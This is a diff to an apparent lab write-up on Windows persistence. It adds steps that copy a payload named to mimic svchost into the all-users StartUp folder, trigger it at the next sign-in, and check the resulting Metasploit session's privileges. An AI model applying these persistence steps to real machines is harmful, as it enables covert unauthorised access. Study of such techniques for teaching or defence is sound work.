@@ -131,8 +131,24 @@ sessions -i 1
 getuid
 ```
 Proof of SYSTEM access:<br>
-<img width="368" height="41" alt="image" src="https://github.com/user-attachments/assets/80936185-b19b-409a-9341-15067674e494" />
-
+<img width="368" height="41" alt="image" src="https://github.com/user-attachments/assets/80936185-b19b-409a-9341-15067674e494" /><br>
+* To put the session away, run in the msfconsole `background`<br>
 ***
 
 ### Exploit 3 - Startup Folder
+* After curling svchost64.exe onto your windows machine, copy it to the all-users start up folder<br>
+`Copy-Item .\svchost64.exe "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\svchost64.exe"`
+* Confirm it landed there<br>
+`dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\"`
+* Trigger it by signing out and signing in again.<br>
+* After a couple seconds, check Kali<br>
+<img width="785" height="92" alt="image" src="https://github.com/user-attachments/assets/f1dce511-a57a-4649-9020-999b59aea721" /><br>
+* Another session has opened!
+* Run the following commands<br>
+```
+sessions -i 2
+getuid
+sysinfo
+```
+Output:<br>
+<img width="532" height="262" alt="image" src="https://github.com/user-attachments/assets/10c1f8c9-5dfc-424f-a67a-90a7280e2b6d" />
